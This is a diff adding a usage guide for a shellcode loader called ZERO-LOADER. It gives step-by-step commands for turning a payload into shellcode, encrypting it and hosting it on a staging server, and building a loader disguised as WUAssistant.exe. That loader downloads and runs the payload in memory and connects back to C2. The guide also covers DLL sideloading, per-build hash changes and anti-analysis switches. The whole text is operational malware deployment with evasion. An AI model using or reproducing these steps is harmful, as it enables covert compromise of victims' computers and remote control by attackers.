@@ -1,0 +1,69 @@
+ZERO-LOADER — USAGE GUIDE
+=========================
+
+REQUIREMENTS
+------------
+- Windows 10/11 x64
+- Visual Studio 2022 (MSVC + ml64)  or  VS Build Tools 2022
+- Python 3.x
+- Donut (https://github.com/TheWover/donut) — only needed if your payload is a PE (.exe/.dll)
+
+
+STEP 1 — Convert PE to shellcode (skip if you already have raw shellcode)
+--------------------------------------------------------------------------
+donut.exe -i <your_payload.exe> -o shellcode.bin
+
+
+STEP 2 — Encrypt
+-----------------
+python Encrypt.py shellcode.bin --url http://<STAGING_SERVER_IP>:<PORT>/payload
+
+  <STAGING_SERVER_IP>  IP/host of the machine serving data.enc to targets
+  <PORT>               any port you want (e.g. 8080)
+
+This generates:
+  - data.enc    (upload this to your staging server)
+  - Payload.h   (compiled into the loader automatically)
+
+
+STEP 3 — Build
+---------------
+build.bat              # standard EXE
+build.bat uac          # EXE with UAC elevation prompt
+
+Output: WUAssistant.exe
+
+
+STEP 4 — Serve data.enc
+------------------------
+On your staging server, serve data.enc at the path you used in Step 2.
+Quick example with Python:
+
+  python -m http.server <PORT>
+
+Make sure the port is open in your firewall.
+
+
+STEP 5 — Deploy
+----------------
+Drop WUAssistant.exe on the target and run it.
+It will:
+  1. Download data.enc from your staging server
+  2. Decrypt and execute the shellcode in memory
+  3. Your payload connects back to your C2
+
+
+DLL SIDELOADING (optional)
+---------------------------
+python SideloadGen.py C:\Windows\System32\<target>.dll
+python Encrypt.py shellcode.bin --url http://<STAGING_SERVER_IP>:<PORT>/payload
+build.bat sideload <target>.dll
+
+Deploy: place the proxy DLL + renamed original (_orig.dll) alongside the host EXE.
+
+
+NOTES
+-----
+- Re-run Steps 2 & 3 each time for a unique binary (new keys, new hash)
+- DEBUG mode: uncomment #define DEBUG in Common.h (logs to debug.log, skips anti-analysis)
+- Go/Sliver payloads: uncomment #define RWX_SHELLCODE in Common.h
